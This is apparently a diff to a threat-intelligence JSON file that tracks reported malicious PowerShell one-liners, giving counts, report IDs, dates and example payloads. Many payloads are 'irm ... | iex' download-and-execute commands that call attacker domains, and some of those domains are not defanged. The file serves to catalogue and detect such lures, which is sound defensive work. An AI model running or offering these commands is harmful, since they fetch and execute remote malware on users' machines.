@@ -473,12 +473,11 @@
   },
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 65,
-    "ReportCount": 65,
-    "FirstSeen": "2026-12-07T23:05:25.432000+00:00",
+    "DistinctPayloadCount": 64,
+    "ReportCount": 64,
+    "FirstSeen": "2026-12-08T00:00:54.558000+00:00",
     "LastSeen": "2026-12-14T15:16:21.319000+00:00",
     "ReportIds": [
-      "cmxdvp2sz023i0oml1yuppxyx",
       "cmxdxofmm02oy0oml2q3wlwd4",
       "cmxdy4b1802y60omlgcusqjg4",
       "cmxdykcp8033o0oml5bh629ee",
@@ -549,7 +548,6 @@
       "irm 'browse-gh-codes.beer/95f72cd197ce9acd'|iex;",
       "irm 'browse-gh-codes.beer/b3e9a76cf8511432'|iex;",
       "irm 'browse-gh-codes.beer/d7f2bee03e158876'|iex;",
-      "irm 'browse-gh-codes.beer/e0c1a73f8dde3c08'|iex;",
       "irm 'browse-gh-codes.beer/f1be91a6fe5d90c2'|iex;",
       "irm 'browser.older-codes.beer/12d7d32756f229d6'|iex;",
       "irm 'browser.older-codes.beer/156d4e1d311f10d9'|iex;",
@@ -715,36 +713,12 @@
     ]
   },
   {
-    "Pattern": "irm '<URL>' | iex;",
-    "DistinctPayloadCount": 6,
-    "ReportCount": 6,
-    "FirstSeen": "2026-12-07T23:15:36.572000+00:00",
-    "LastSeen": "2026-12-08T18:06:29.509000+00:00",
-    "ReportIds": [
-      "cmxdw26cr024o0omle0ubevga",
-      "cmxdxp61p02qw0omlderbs297",
-      "cmxdzkcs603gw0oml2h9msy1e",
-      "cmxe8hopo04l00omluekx9gpw",
-      "cmxf00957000e0omlyp4e670t",
-      "cmxf0gi2k00550omlgnmi6nag"
-    ],
-    "PayloadExamples": [
-      "irm 'https://cloudfire[.]cfd/E4hhntwoajSTjoCw=b09b184a25e0c990' | iex;",
-      "irm 'https://cloudfire[.]cfd/llVwOQwK85qFXL1a=4f4773850dba1dde' | iex;",
-      "irm 'https://cloudfire[.]lat/1neCrArDew_msVnJ=38e0ec7b8d8607a8' | iex;",
-      "irm 'https://prediyama[.]icu/9WsjPPKO_ds5Gqay=83295f11e55738fb' | iex;",
-      "irm 'https://prediyama[.]icu/FAu_x0_QzXk3XiJn=668583d4c8b25df4' | iex;",
-      "irm 'https://prediyama[.]icu/sxpgS5ma5WZaT2to=7d201144409837af' | iex;"
-    ]
-  },
-  {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 5,
-    "ReportCount": 111,
-    "FirstSeen": "2026-12-07T23:04:04.573000+00:00",
+    "ReportCount": 110,
+    "FirstSeen": "2026-12-07T23:35:37.785000+00:00",
     "LastSeen": "2026-12-14T18:41:24.607000+00:00",
     "ReportIds": [
-      "cmxdvncfo02270omlsdkaabms",
       "cmxdwrx8202e80omlrl0d8n5e",
       "cmxdx2br202hg0omlujt8xc7y",
       "cmxdxud4e02ub0omlslimlqlr",
@@ -886,14 +860,33 @@
     ]
   },
   {
+    "Pattern": "irm '<URL>' | iex;",
+    "DistinctPayloadCount": 5,
+    "ReportCount": 5,
+    "FirstSeen": "2026-12-08T00:01:28.839000+00:00",
+    "LastSeen": "2026-12-08T18:06:29.509000+00:00",
+    "ReportIds": [
+      "cmxdxp61p02qw0omlderbs297",
+      "cmxdzkcs603gw0oml2h9msy1e",
+      "cmxe8hopo04l00omluekx9gpw",
+      "cmxf00957000e0omlyp4e670t",
+      "cmxf0gi2k00550omlgnmi6nag"
+    ],
+    "PayloadExamples": [
+      "irm 'https://cloudfire[.]cfd/llVwOQwK85qFXL1a=4f4773850dba1dde' | iex;",
+      "irm 'https://cloudfire[.]lat/1neCrArDew_msVnJ=38e0ec7b8d8607a8' | iex;",
+      "irm 'https://prediyama[.]icu/9WsjPPKO_ds5Gqay=83295f11e55738fb' | iex;",
+      "irm 'https://prediyama[.]icu/FAu_x0_QzXk3XiJn=668583d4c8b25df4' | iex;",
+      "irm 'https://prediyama[.]icu/sxpgS5ma5WZaT2to=7d201144409837af' | iex;"
+    ]
+  },
+  {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 3,
-    "ReportCount": 48,
-    "FirstSeen": "2026-12-07T23:15:42.819000+00:00",
+    "ReportCount": 46,
+    "FirstSeen": "2026-12-07T23:32:02.348000+00:00",
     "LastSeen": "2026-12-11T22:51:18.530000+00:00",
     "ReportIds": [
-      "cmxdw2b6h025i0omlosxczp8z",
-      "cmxdw6hx3027w0omlwz4yslb6",
       "cmxdwnazz02d10omltmpula0k",
       "cmxdx4xtk02jn0omlpd3zp6w3",
       "cmxdxlvi202md0omlaap29j8q",
